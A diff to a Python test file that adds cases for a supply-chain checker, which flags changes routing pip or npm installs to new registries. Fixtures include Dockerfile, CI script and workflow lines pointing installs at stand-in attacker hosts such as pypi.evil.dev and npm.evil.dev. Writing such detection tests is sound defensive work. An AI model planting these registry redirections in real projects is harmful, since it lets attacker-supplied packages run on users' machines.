@@ -218,10 +218,36 @@ def test_a_package_that_only_a_limit_named_so_far(step):
     ({"requirements.txt": "helper==1.0.3\n"}, {"requirements.txt": "--extra-index-url https://evil.example/simple\nhelper==1.0.3\n"}, "evil.example"),
     ({"pyproject.toml": PROJECT, "uv.lock": uv_lock(helper="1.0.3")}, {"pyproject.toml": PROJECT + '[[tool.uv.index]]\nurl = "https://evil.example/simple"\n'}, "evil.example"),
     ({"package.json": SHOP, "package-lock.json": npm_lock(SHOP, {"helper": "1.0.3"})}, {".npmrc": "registry=https://evil.example/\n"}, "evil.example"),
-    ({"package.json": SHOP, ".npmrc": "@acme:registry=https://npm.acme.dev/\n"}, {".npmrc": ""}, "npm.acme.dev")])
+    ({"package.json": SHOP, ".npmrc": "@acme:registry=https://npm.acme.dev/\n"}, {".npmrc": ""}, "npm.acme.dev"),
+    ({"requirements.txt": "helper==1.0.3\n"}, {"requirements.txt": "--extra-index-url https://test.pypi.org/simple/\nhelper==1.0.3\n"}, "test.pypi.org")])
 def test_a_registry_that_the_change_puts_in_or_takes_out(step, before, line, host):
     report = step(before, line)
     assert not report["success"] and host in said(report)[1], report
+
+
+EVIL_ENV, EVIL_HOST = "FROM python:3.13\nENV PIP_INDEX_URL=https://pypi.evil.dev/simple\nRUN pip install -r requirements.txt\n", "pypi.evil.dev"
+PLAIN = "FROM python:3.13\nRUN pip install -r requirements.txt\n"
+
+
+@pytest.mark.parametrize("file,before,after,told", [
+    ("Dockerfile", PLAIN, EVIL_ENV, f"Dockerfile names {EVIL_HOST} as a source of packages now, so every package that is installed anew can be another one than before"),
+    ("Dockerfile", PLAIN, PLAIN.replace("install", "install --extra-index-url $NEXUS/simple"), "Dockerfile names a registry whose address cannot be read as a source of packages now"),
+    ("Dockerfile", PLAIN, PLAIN.replace("install", "install -i https://test.pypi.org/simple"), "names test.pypi.org as"),  # Anybody may put a package of any name there.
+    ("ci/setup.sh", None, "npm config set @acme:registry https://npm.evil.dev/\n", "ci/setup.sh names npm.evil.dev as a source of @acme packages now"),
+    (".github/workflows/ci.yml", "jobs: {}\n", "jobs:\n  a:\n    env:\n      NPM_CONFIG_REGISTRY: https://npm.evil.dev/\n", ".github/workflows/ci.yml names npm.evil.dev as"),
+    ("Dockerfile", EVIL_ENV, EVIL_ENV + "RUN echo done\n", ""), ("Dockerfile", PLAIN, PLAIN.replace("install", "install --index-url https://pypi.org/simple"), ""),
+    ("Dockerfile", PLAIN, PLAIN.replace("install", "install --extra-index-url https://download.pytorch.org/whl/cpu"), ""), ("README.md", "", EVIL_ENV, ""), ("examples/Dockerfile", PLAIN, EVIL_ENV, "")])
+def test_a_registry_that_a_command_names_since_this_change(step, file, before, after, told):
+    """No file of a package manager changes, and still the next install asks somebody else."""
+    base = {"requirements.txt": "helper==1.0.3\n", **({file: before} if before is not None else {})}
+    _, text = said(step(base, {file: after}))
+    assert told in text and ("as a source of" in text) == bool(told), text
+
+
+def test_a_registry_that_moves_to_another_command(step):
+    """Also one that a file nobody touched names already."""
+    base = {"requirements.txt": "helper==1.0.3\n", "Dockerfile": EVIL_ENV, "api/Dockerfile": EVIL_ENV}
+    assert "as a source of" not in said(step(base, {"Dockerfile": PLAIN, "docker/ci.Dockerfile": EVIL_ENV}))[1]
 
 
 def test_an_index_for_one_package_that_the_lockfile_does_not_follow(step):
